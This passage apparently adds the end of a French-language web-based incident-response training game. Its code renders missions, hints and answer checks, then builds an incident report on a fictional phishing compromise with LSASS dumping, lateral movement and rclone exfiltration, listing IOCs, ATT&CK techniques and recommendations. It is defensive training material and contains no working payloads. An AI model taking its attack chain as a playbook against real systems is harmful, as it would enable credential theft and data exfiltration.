+      html+=`<div class="opts">${m.opts.map(([k,t])=>`<label><input type="checkbox" value="${k}" ${ok?"disabled":""} ${ok&&S.solved[m.id].split(",").includes(k)?"checked":""}> ${t}</label>`).join("")}</div>${ok?"":`<button class="btn small" data-sub="${m.id}" style="margin-top:6px">Valider</button>`}`;
+    }else{
+      html+=ok?`<div class="mono" style="color:var(--green)">→ ${esc(S.solved[m.id])}</div>`:`<div class="row"><input type="text" id="in-${m.id}" placeholder="Ta réponse" spellcheck="false" autocomplete="off"><button class="btn small" data-sub="${m.id}">Valider</button></div>`;
+    }
+    html+=`<div class="fb" id="fb-${m.id}"></div>`;
+    for(let k=0;k<nh;k++)html+=`<div class="hint">💡 ${m.hints[k]}</div>`;
+    if(!ok&&nh<m.hints.length)html+=`<button class="btn ghost small" style="margin-top:8px" data-hint="${m.id}">Indice (−25 pts)</button>`;
+    html+=`</div>`;
+  });
+  el.innerHTML=html;
+  el.querySelectorAll("[data-hint]").forEach(b=>b.onclick=()=>{S.hints[b.dataset.hint]=(S.hints[b.dataset.hint]||0)+1;save();render();document.getElementById("M-"+b.dataset.hint).scrollIntoView({block:"center"})});
+  el.querySelectorAll("[data-sub]").forEach(b=>{const id=b.dataset.sub;const m=MISSIONS.find(x=>x.id===id);
+    const submit=()=>{let val;
+      if(m.type==="triage")val=ALERTS.map(a=>(S.triage[a.id]||"").toLowerCase()).join("");
+      else if(m.type==="multi")val=[...document.querySelectorAll(`#M-${id} input:checked`)].map(c=>c.value).sort().join(",");
+      else val=norm(document.getElementById("in-"+id).value);
+      if(!val)return;
+      const fb=document.getElementById("fb-"+id);
+      if(check(id,val)){S.solved[id]=m.type==="triage"?"triage validé":val;save();toast(`✅ +${m.pts} pts — ${m.title}`);render();const n=document.getElementById("M-"+id);n&&n.scrollIntoView({block:"center"})}
+      else{fb.className="fb ko";fb.textContent=m.type==="triage"?"✗ Au moins une alerte est mal qualifiée.":m.type==="multi"?"✗ Sélection incorrecte : il manque une bonne action ou tu en as coché une mauvaise.":"✗ Ce n'est pas ça. Retourne dans les données."}
+    };
+    b.onclick=submit;const inp=document.getElementById("in-"+id);if(inp)inp.onkeydown=e=>{if(e.key==="Enter")submit()};
+  });
+  const rep=document.getElementById("rep");
+  if(rep)rep.onclick=()=>{const o=document.getElementById("repo");o.style.display="";o.textContent=report()};
+}
+function report(){
+  const s=S.solved;
+  return `RAPPORT D'INCIDENT — HÉLIOS ÉNERGIE
+Réf. : IR-2026-1130-01 · Analyste : ${S.pseudo||"analyste"} · Gravité : CRITIQUE
+
+1. RÉSUMÉ
+Le 30/11/2026, un courriel de phishing usurpant le domaine d'Hélios a conduit
+à la compromission du poste WS-COMPTA-07, au vol d'identifiants d'administration
+et à l'exfiltration de données financières depuis SRV-FILE-01.
+
+2. CHRONOLOGIE
+09:12  Courriel piégé de ${s.m2} (relais ${s.m3}) → c.marchand
+09:31  Ouverture de Facture_2026-11.xlsm, ${s.m4} lance PowerShell encodé
+09:31  Téléchargement de ${s.m5}
+09:32  Persistance : tâche planifiée « HeliosUpdater »
+09:32  Beacon C2 vers ${s.m7} toutes les ${s.m8} s
+09:48  Reconnaissance du domaine (whoami, net group, nltest)
+09:55  Connexion RDP de l'admin (ticket INC-9921) → identifiants en mémoire
+10:04  Dump LSASS via comsvcs.dll (${(s.m9||"").toUpperCase()})
+10:18  Mouvement latéral vers SRV-FILE-01 avec ${s.m10}
+10:22  Exfiltration du partage ${s.m12} avec ${s.m11} vers MEGA (89.44.9.243)
+
+3. INDICATEURS DE COMPROMISSION
+Domaines : he1ios-energie.fr, cdn-update.he1ios-energie.fr
+IP       : 185.243.115.84, 45.137.21.9, 89.44.9.243
+Fichiers : svchost32.exe (SHA-256 9f2c4e81…8091), C:\\Users\\Public\\dbg.dmp,
+           C:\\ProgramData\\wsh\\rclone.exe, rc.conf
+
+4. MITRE ATT&CK
+T1566.001 Pièce jointe de phishing   T1204.002 Exécution par l'utilisateur
+T1059.001 PowerShell                 T1027 Commande obfusquée (Base64)
+T1053.005 Tâche planifiée            T1071.001 C2 via protocole web
+T1003.001 Dump de LSASS              T1078.002 Compte de domaine valide
+T1021.002 Partages SMB               T1567.002 Exfiltration vers stockage cloud
+
+5. ALERTES FAUX POSITIFS
+A-103 (scan Nessus CHG-4471), A-104 (erreur de saisie r.lefevre),
+A-106 (t.nguyen en déplacement à Montréal), A-108 (sauvegarde Veeam CHG-4460)
+
+6. RECOMMANDATIONS
+- Bloquer les macros des fichiers venant d'Internet (GPO Office)
+- Interdire la connexion des comptes admin du domaine sur les postes (modèle en tiers)
+- Activer Credential Guard / protection LSA (RunAsPPL)
+- Mettre en place DMARC en « reject » et surveiller les domaines sosies
+- Alerter sur rclone et sur les flux sortants vers les services de stockage cloud`;
+}
+
+/* ================= Démarrage ================= */
+function start(){document.getElementById("intro").style.display="none";document.getElementById("who").textContent="👤 "+(S.pseudo||"analyste");render()}
+if(S.pseudo)start();
+document.getElementById("start").onclick=()=>{S.pseudo=document.getElementById("pseudo").value.trim()||"analyste";save();start()};
+document.getElementById("pseudo").onkeydown=e=>{if(e.key==="Enter")document.getElementById("start").click()};
+// horloge
+const T0=Date.now();setInterval(()=>{const x=10*3600+47*60+Math.floor((Date.now()-T0)/1000);document.getElementById("clock").textContent=`30/11/2026 ${pad(Math.floor(x/3600)%24)}:${pad(Math.floor(x/60)%60)}:${pad(x%60)} · Europe/Paris`},1000);
+</script>
+</body>
+</html>
